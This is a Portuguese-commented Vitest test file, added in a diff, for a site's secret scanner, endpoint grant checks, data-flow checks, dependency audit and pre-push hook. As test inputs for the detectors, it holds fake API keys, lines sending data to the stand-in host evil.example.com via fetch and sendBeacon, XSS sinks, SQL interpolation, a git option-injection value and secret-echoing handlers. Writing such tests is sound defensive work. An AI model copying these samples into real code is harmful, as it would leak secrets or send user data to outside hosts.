@@ -1,0 +1,320 @@
+// Testes das verificações DevSecOps. Os "segredos" de exemplo são montados por concatenação para que
+// o próprio check-doc-secrets não acuse este arquivo (nenhum valor aqui é credencial real).
+import { describe, expect, it, vi } from "vitest"
+import { checkForbiddenTracked, parseAddedLines, rangeArgs, run as runSecrets, scanText, VOTE_CODE_LIST_THRESHOLD, ALLOW_MARKER } from "./check-doc-secrets.mjs"
+import { allowedMethods, checkAll, checkEndpoint, envNames, isFunctionFile, run as runGrants } from "./rpc-grants-check.mjs"
+import { checkBundleConfig, checkClientSource, checkDataFlow, checkEnvExample, checkIgnored, checkPublicVoteCodes, checkServerSource, checkVoteHashes, gitIgnores, run as runDataApi } from "./data-api-check.mjs"
+import { evaluateAudit } from "./check-deps-audit.mjs"
+import { checkPushMatchesDisk, parsePushRefs, STEPS, summarize } from "./pre-push.mjs"
+import { report } from "./lib.mjs"
+
+const rules = (findings) => findings.map((f) => f.rule)
+const fake = (...parts) => parts.join("")
+
+describe("check-doc-secrets", () => {
+  it.each([
+    ["google-api-key", fake("AIza", "Sy", "A".repeat(33))],
+    ["github-token", fake("gh", "p_", "a".repeat(36))],
+    ["aws-access-key", fake("AK", "IA", "ABCDEFGHIJKLMNOP")],
+    ["private-key", fake("-----BEGIN RSA ", "PRIVATE KEY-----")],
+    ["slack-token", fake("xo", "xb-", "1234567890-abc")],
+    ["stripe-live-key", fake("sk", "_live_", "a".repeat(20))],
+    ["llm-api-key", fake("sk", "-ant-", "a".repeat(40))],
+    ["jwt", fake("ey", "JhbGciOiJIUzI1NiJ9", ".", "ey", "JzdWIiOiIxMjM0NTY3ODkwIn0", ".", "abcdefghijklmnop")],
+    ["url-credentials", fake("https://", "user:", "senha123@", "exemplo.com/db")],
+  ])("acusa %s", (rule, secret) => {
+    expect(rules(scanText("x.md", `texto ${secret} texto`))).toContain(rule)
+  })
+
+  it("acusa variável de segredo preenchida, com o número da linha", () => {
+    const findings = scanText(".env.example", fake("# comentário\nYOUTUBE_API_KEY=", "abcd1234efgh5678\n"))
+    expect(findings).toEqual([expect.objectContaining({ rule: "secret-assignment", line: 2 })])
+  })
+
+  it.each(["YOUTUBE_API_KEY=", "YOUTUBE_API_KEY=<sua-chave>", "TOKEN=${TOKEN}", "API_KEY=changeme", "const apiKey = process.env.YOUTUBE_API_KEY"])(
+    "não acusa placeholder: %s",
+    (line) => expect(scanText("x", line)).toEqual([]),
+  )
+
+  it("variável vazia não pega o valor da linha seguinte (regressão do \\s*)", () => {
+    expect(scanText(".env.example", "YOUTUBE_API_KEY=\nSITE_NAME=RevoCastAtleticaRevoada\n")).toEqual([])
+  })
+
+  it("libera só a regra nomeada no marcador da linha", () => {
+    const key = fake("AIza", "B".repeat(35))
+    expect(scanText("x.md", `${key} <!-- ${ALLOW_MARKER}:google-api-key -->`)).toEqual([])
+    expect(rules(scanText("x.md", `${key} <!-- ${ALLOW_MARKER}:jwt -->`))).toEqual(["google-api-key"])
+    expect(rules(scanText("x.md", `${key} <!-- ${ALLOW_MARKER} -->`))).toEqual(["google-api-key"])
+  })
+
+  it.each([
+    ["const com token", fake("const API_TOKEN = \"abcd1234", "efgh5678ijkl\"")],
+    ["JSON com nome entre aspas", fake("{\"YOUTUBE_API_KEY\": \"abcd1234", "efgh5678ijkl\"}")],
+    ["item de lista Markdown", fake("- API_KEY=abcd1234", "efgh")],
+    ["export no shell", fake("export DB_PASSWORD=minhasenha", "forte")],
+  ])("acusa segredo em %s", (_case, line) => {
+    expect(rules(scanText("x", line))).toEqual(["secret-assignment"])
+  })
+
+  it.each([
+    "YOUTUBE_API_KEY: obrigatória no painel da Vercel",
+    "  YOUTUBE_API_KEY: apiKeyFromEnv,",
+    'const STORAGE_KEY = "revocast:voting:sessions:v2"',
+    'const FAKE_KEY = "test-key-not-real"',
+  ])("não acusa nome de chave que não é segredo: %s", (line) => {
+    expect(scanText("x", line)).toEqual([])
+  })
+
+  it("histórico: separa as linhas adicionadas por commit e arquivo, ignorando remoções", () => {
+    const patch = ["commit:abc123", "diff --git a/R.md b/R.md", "--- a/R.md", "+++ b/R.md", "@@ -1 +1 @@", "-velha", "+nova", " contexto",
+      "commit:def456", "diff --git a/x b/x", "--- a/x", "+++ /dev/null", "-apagada"].join("\n")
+    expect(parseAddedLines(patch)).toEqual([{ commit: "abc123", file: "R.md", lines: ["nova"] }])
+  })
+
+  it("histórico: só aceita intervalos seguros (nada que vire opção do git)", () => {
+    expect(rangeArgs("abc123@new")).toEqual(["abc123", "--not", "--remotes"])
+    expect(rangeArgs("a1b2..c3d4")).toEqual(["a1b2..c3d4"])
+    expect(() => rangeArgs("--output=/tmp/x")).toThrow("intervalo inválido")
+    expect(() => rangeArgs("a..b c")).toThrow("intervalo inválido")
+  })
+
+  it(`acusa lista com ${VOTE_CODE_LIST_THRESHOLD}+ códigos de votação, mas não um exemplo isolado`, () => {
+    const codes = ["ABCD", "BCDE", "CDEF", "DEFG", "EFGH"].map((part) => `RV-${part}-2345`) // montados em tempo de execução
+    expect(rules(scanText("lista.txt", codes.join("\n")))).toEqual(["vote-code-list"])
+    expect(scanText("README.md", "npm run vote-codes -- validate RV-ABCD-2345")).toEqual([])
+  })
+
+  it("acusa lista de códigos em minúsculas (o site aceita) e conta repetidos uma vez", () => {
+    const codes = ["ABCD", "BCDE", "CDEF", "DEFG", "EFGH"].map((part) => `rv-${part.toLowerCase()}-2345`)
+    expect(rules(scanText("lista.txt", codes.join("\n")))).toEqual(["vote-code-list"])
+    expect(scanText("x.txt", ["RV-ABCD-2345", "rv-abcd-2345", "Rv-Abcd-2345", "RV-BCDE-2345"].join(" "))).toEqual([])
+  })
+
+  it("acusa .env e private/ versionados, mas não o .env.example", () => {
+    expect(checkForbiddenTracked([".env", "app/.env.local", "private/vote-codes.txt", ".env.example", "src/env.ts"]).map((f) => f.file))
+      .toEqual([".env", "app/.env.local", "private/vote-codes.txt"])
+  })
+})
+
+describe("rpc:grants-check", () => {
+  const goodHandler = `
+    export default async function handler(request, response) {
+      if (request.method !== "GET") { response.setHeader("Allow", "GET"); respond(response, 405, {}); return }
+      const apiKey = process.env.YOUTUBE_API_KEY
+      fetch(url + apiKey)
+      respond(response, 502, { error: "Erro genérico." })
+    }`
+  const grant = { methods: ["GET"], access: "public", env: ["YOUTUBE_API_KEY"] }
+
+  it("aprova handler que respeita a concessão", () => {
+    expect(checkEndpoint("api/x.ts", goodHandler, grant)).toEqual([])
+  })
+
+  it("aceita método desestruturado e chave usada só para chamar a API", () => {
+    const source = goodHandler.replace(`if (request.method !== "GET")`, `const { method } = request\n      if (method !== "GET")`)
+    expect(checkEndpoint("api/x.ts", source, grant)).toEqual([])
+  })
+
+  it("só exige concessão de arquivo que a Vercel publica como função", () => {
+    expect(["api/a.ts", "api/x.test.ts", "api/_lib.ts", "api/x/_h.ts", "api/t.d.ts", "api/README.md", "api/d.json"].filter(isFunctionFile))
+      .toEqual(["api/a.ts", "api/x.test.ts"])
+  })
+
+  it("deduz métodos e variáveis de ambiente do código", () => {
+    expect([...allowedMethods(`if (req.method === "POST") {}; if (request.method !== 'GET') {}`)]).toEqual(["POST", "GET"])
+    expect([...envNames("process.env.A; process.env['B']; const { C, D: d } = process.env")]).toEqual(["A", "B", "C", "D"])
+  })
+
+  it.each([
+    ["missing-grant", goodHandler, undefined],
+    ["no-method-guard", goodHandler.replace(/request\.method !== "GET"/, "true"), grant],
+    ["method-not-granted", goodHandler, { ...grant, methods: [] }],
+    ["method-not-implemented", goodHandler, { ...grant, methods: ["GET", "POST"] }],
+    ["no-allow-header", goodHandler.replace(`response.setHeader("Allow", "GET"); `, ""), grant],
+    ["env-not-granted", goodHandler, { ...grant, env: [] }],
+    ["cors-wildcard", goodHandler.replace("fetch(", `response.setHeader("Access-Control-Allow-Origin", "*"); fetch(`), grant],
+    ["secret-echo", goodHandler.replace("fetch(url + apiKey)", "console.log(apiKey)"), grant],
+    ["error-detail-leak", goodHandler.replace(`{ error: "Erro genérico." }`, "{ error: error.message }"), grant],
+    ["unsupported-access", goodHandler, { ...grant, access: "authenticated" }],
+    ["no-default-export", goodHandler.replace("export default ", ""), grant],
+    ["secret-echo", goodHandler.replace("fetch(url + apiKey)", "respond(response, 200, {\n key: apiKey,\n })"), grant],
+    ["secret-echo", goodHandler.replace("const apiKey = process.env.YOUTUBE_API_KEY", "const { YOUTUBE_API_KEY: k } = process.env").replace("fetch(url + apiKey)", "response.end(k)"), grant],
+    ["env-not-granted", goodHandler.replace("fetch(url + apiKey)", "const env = process.env; const p = env.DB_PASSWORD"), grant],
+    ["error-detail-leak", goodHandler.replace(`{ error: "Erro genérico." }`, "{ error: `${error}` }"), grant],
+    ["cors-wildcard", goodHandler.replace("fetch(", `response.writeHead(200, { "Access-Control-Allow-Origin": "*" }); fetch(`), grant],
+    ["no-method-guard", goodHandler.replace(/if \(request\.method !== "GET"\)/, '// if (request.method !== "GET")\n if (true)'), grant],
+  ])("acusa %s", (rule, source, g) => {
+    expect(rules(checkEndpoint("api/x.ts", source, g))).toContain(rule)
+  })
+
+  it("acusa concessão órfã e arquivo novo em api/ sem concessão (ex.: um teste deixado ali)", () => {
+    const findings = checkAll(["api/x.ts", "api/x.test.ts"], { endpoints: { "api/x.ts": grant, "api/old.ts": grant } }, () => goodHandler)
+    expect(findings.map((f) => [f.rule, f.message.includes("api/old.ts") ? "api/old.ts" : f.file])).toEqual([
+      ["missing-grant", "api/x.test.ts"],
+      ["stale-grant", "api/old.ts"],
+    ])
+  })
+})
+
+describe("data-api:check", () => {
+  it.each([
+    ["client-process-env", "const k = process.env.YOUTUBE_API_KEY"],
+    ["client-env-not-exposed", "import.meta.env.YOUTUBE_API_KEY"],
+    ["client-secret-env", "import.meta.env.VITE_API_SECRET"],
+    ["xss-sink", "<div dangerouslySetInnerHTML={{ __html: x }} />"],
+    ["xss-sink", "el.innerHTML = data"],
+    ["xss-sink", "eval(code)"],
+    ["xss-sink", "el.innerHTML += data"],
+    ["xss-sink", "el.insertAdjacentHTML('beforeend', data)"],
+    ["client-secret-env", "import.meta.env['VITE_API_SECRET']"],
+    ["client-secret-env", "const { VITE_API_SECRET } = import.meta.env"],
+    ["host-not-allowed", `fetch("https://evil.example.com/x")`],
+    ["host-not-allowed", `fetch ("//evil.example.com/x")`],
+    ["host-not-allowed", `new URL("/x", "https://evil.example.com")`],
+    ["host-not-allowed", `navigator.sendBeacon("https://evil.example.com", data)`],
+    ["host-dynamic", "fetch(`https://${host}/x`)"],
+  ])("navegador: acusa %s", (rule, source) => {
+    expect(rules(checkClientSource("src/x.ts", source))).toContain(rule)
+  })
+
+  it("navegador: aceita variáveis embutidas do Vite e VITE_ públicas", () => {
+    expect(checkClientSource("src/x.ts", "import.meta.env.BASE_URL + import.meta.env.DEV + import.meta.env.VITE_SITE_NAME")).toEqual([])
+  })
+
+  it("navegador: link comum (href) não é consulta de rede; === não é atribuição", () => {
+    expect(checkClientSource("src/x.ts", `const a = "https://www.instagram.com/x"; if (el.innerHTML === y) {}; fetch("/api/episodes")`)).toEqual([])
+  })
+
+  it("servidor: toda URL literal precisa ser de host aprovado, mesmo guardada em variável", () => {
+    expect(rules(checkServerSource("api/x.ts", `const u = "https://evil.example.com"; fetch(u)`))).toEqual(["host-not-allowed"])
+    expect(rules(checkServerSource("api/x.ts", "const u = `https://${host}/x`"))).toEqual(["host-dynamic"])
+    expect(checkServerSource("api/x.ts", `new URL("https://www.googleapis.com/youtube/v3/channels") // https://evil.example.com`)).toEqual([])
+  })
+
+  it("vite.config: acusa define com process.env, envPrefix e loadEnv sem prefixo", () => {
+    expect(rules(checkBundleConfig("vite.config.ts", `export default { define: { K: process.env.K }, envPrefix: "" }; loadEnv(mode, root, "")`)))
+      .toEqual(["bundle-env-leak", "bundle-env-leak", "bundle-env-leak"])
+    expect(checkBundleConfig("vite.config.ts", `export default defineConfig({ base: "./", plugins: [react()] })`)).toEqual([])
+  })
+
+  it("URL insegura: o log mostra só o host, nunca usuário e senha", () => {
+    const [finding] = checkDataFlow("src/x.ts", fake('"http://user:', 'senha123@db.example.com/x"'))
+    expect(finding.message).toBe("URL sem HTTPS para db.example.com")
+  })
+
+  it.each([
+    ["insecure-url", `const u = "http://exemplo.com"`],
+    ["sql-interpolation", "db.query(`SELECT * FROM votos WHERE id = ${id}`)"],
+  ])("fluxo: acusa %s", (rule, source) => {
+    expect(rules(checkDataFlow("api/x.ts", source))).toContain(rule)
+  })
+
+  it("fluxo: aceita host aprovado, chamada relativa, namespace SVG e localhost", () => {
+    const source = `fetch("/api/episodes"); new URL("https://www.googleapis.com/youtube/v3/channels"); "http://www.w3.org/2000/svg"; "http://localhost:5173"`
+    expect(checkDataFlow("src/x.ts", source)).toEqual([])
+  })
+
+  it(".env.example: acusa segredo preenchido e segredo com VITE_", () => {
+    expect(rules(checkEnvExample("YOUTUBE_API_KEY=abc\nVITE_TOKEN=\nSITE_NAME=RevoCast"))).toEqual(["env-example-value", "client-secret-env"])
+    expect(checkEnvExample("# opcional\nYOUTUBE_API_KEY=")).toEqual([])
+    expect(checkEnvExample('YOUTUBE_API_KEY=""\nA_TOKEN= # preencher na Vercel')).toEqual([])
+    expect(rules(checkEnvExample("export B_KEY=abc"))).toEqual(["env-example-value"])
+  })
+
+  it("hashes da votação: aceita só SHA-256 hexadecimal sem repetição", () => {
+    const hash = "a".repeat(64)
+    expect(checkVoteHashes(JSON.stringify([hash, "b".repeat(64)]))).toEqual([])
+    expect(rules(checkVoteHashes(JSON.stringify(["RV-ABCD-2345"])))).toEqual(["vote-hashes-shape"])
+    expect(rules(checkVoteHashes(JSON.stringify([hash, hash])))).toEqual(["vote-hashes-duplicate"])
+    expect(rules(checkVoteHashes("{"))).toEqual(["vote-hashes-json"])
+    expect(rules(checkVoteHashes("{}"))).toEqual(["vote-hashes-shape"])
+  })
+
+  it("public/: acusa código de votação em texto puro", () => {
+    expect(rules(checkPublicVoteCodes("public/x.txt", "RV-ABCD-2345"))).toEqual(["public-vote-code"])
+  })
+
+  it(".gitignore: confere pelas regras reais do Git (negação com ! também conta)", () => {
+    expect(checkIgnored(() => true)).toEqual([])
+    expect(checkIgnored((path) => path !== ".env.local").map((f) => f.message)).toEqual([expect.stringContaining(".env.local")])
+  })
+
+  it(".gitignore deste repositório: git check-ignore confirma private/ e .env*", () => {
+    expect(gitIgnores("private/vote-codes.txt")).toBe(true)
+    expect(gitIgnores(".env.local")).toBe(true)
+    expect(gitIgnores("src/app/App.tsx")).toBe(false)
+  })
+})
+
+describe("check-deps-audit", () => {
+  const audit = (counts, vulns = {}) => ({ metadata: { vulnerabilities: { info: 0, low: 0, moderate: 0, high: 0, critical: 0, ...counts } }, vulnerabilities: vulns })
+
+  it("aprova sem vulnerabilidades altas ou críticas e avisa as moderadas", () => {
+    const result = evaluateAudit(audit({ moderate: 1 }, { foo: { name: "foo", severity: "moderate" } }))
+    expect(result.ok).toBe(true)
+    expect(result.warnings).toEqual(["1 moderate: foo"])
+  })
+
+  it("reprova vulnerabilidade alta ou crítica, citando o pacote", () => {
+    const result = evaluateAudit(audit({ high: 1, critical: 1 }, { a: { name: "a", severity: "high" }, b: { name: "b", severity: "critical" } }))
+    expect(result.ok).toBe(false)
+    expect(result.findings.map((f) => [f.rule, f.message.includes(f.rule === "vuln-high" ? "a" : "b")])).toEqual([["vuln-critical", true], ["vuln-high", true]])
+  })
+
+  it("reprova quando o npm audit não responde (sem rede ou registro fora do ar)", () => {
+    expect(evaluateAudit({ error: { summary: "getaddrinfo ENOTFOUND" } })).toMatchObject({ ok: false, findings: [{ rule: "audit-unavailable" }] })
+    expect(evaluateAudit(undefined).ok).toBe(false)
+  })
+})
+
+describe("relatório", () => {
+  it("não ter lido nada reprova (não é 'nenhum problema')", () => {
+    vi.spyOn(console, "error").mockImplementation(() => {})
+    vi.spyOn(console, "log").mockImplementation(() => {})
+    expect(report("x", [], { checked: 0, minChecked: 1 })).toBe(1)
+    expect(report("x", [], { checked: 3, minChecked: 1 })).toBe(0)
+  })
+})
+
+describe("pre-push", () => {
+  it("roda as verificações na ordem: estáticas, tipos, testes, build e auditoria", () => {
+    expect(STEPS.map((s) => s.script)).toEqual(["check-doc-secrets", "rpc:grants-check", "data-api:check", "typecheck", "test", "build", "check-deps-audit"])
+  })
+
+  it("lê as refs do hook: branch existente, branch nova e remoção", () => {
+    const zero = "0".repeat(40)
+    const stdin = [`refs/heads/v3 ${"a".repeat(40)} refs/heads/v3 ${"b".repeat(40)}`, `refs/heads/nova ${"c".repeat(40)} refs/heads/nova ${zero}`, `(delete) ${zero} refs/heads/velha ${"d".repeat(40)}`, ""].join("\n")
+    const { pushed, ranges } = parsePushRefs(stdin)
+    expect(pushed.map((p) => p.localRef)).toEqual(["refs/heads/v3", "refs/heads/nova"])
+    expect(ranges).toEqual([`${"b".repeat(40)}..${"a".repeat(40)}`, `${"c".repeat(40)}@new`])
+    ranges.forEach((r) => expect(() => rangeArgs(r)).not.toThrow())
+  })
+
+  it("modo hook: reprova pasta suja e envio de commit que não é o HEAD", () => {
+    const pushed = [{ localRef: "refs/heads/outra", localSha: "f".repeat(40) }]
+    expect(checkPushMatchesDisk({ pushed, status: " M README.md\n", head: "e".repeat(40), commitOf: (sha) => sha })).toHaveLength(2)
+    expect(checkPushMatchesDisk({ pushed, status: "", head: "f".repeat(40), commitOf: (sha) => sha })).toEqual([])
+  })
+
+  it("reprova se qualquer etapa falhar e lista quais", () => {
+    const ok = summarize([{ script: "a", what: "", ok: true, ms: 1 }, { script: "b", what: "", ok: true, ms: 2 }])
+    const bad = summarize([{ script: "a", what: "", ok: false, ms: 1 }, { script: "b", what: "", ok: true, ms: 2 }])
+    expect(ok.ok).toBe(true)
+    expect(bad.ok).toBe(false)
+    expect(bad.text).toContain("reprovado: a.")
+  })
+})
+
+describe("integração: o próprio repositório passa nas verificações locais", () => {
+  // Pega, por exemplo, um teste novo com códigos de votação literais ou um endpoint novo sem concessão.
+  it.each([
+    ["check-doc-secrets", () => runSecrets([])],
+    ["rpc:grants-check", runGrants],
+    ["data-api:check", runDataApi],
+  ])("%s", (_name, run) => {
+    const errors = []
+    vi.spyOn(console, "error").mockImplementation((line) => errors.push(line))
+    vi.spyOn(console, "log").mockImplementation(() => {})
+    expect(run(), errors.join("\n")).toBe(0)
+  })
+})
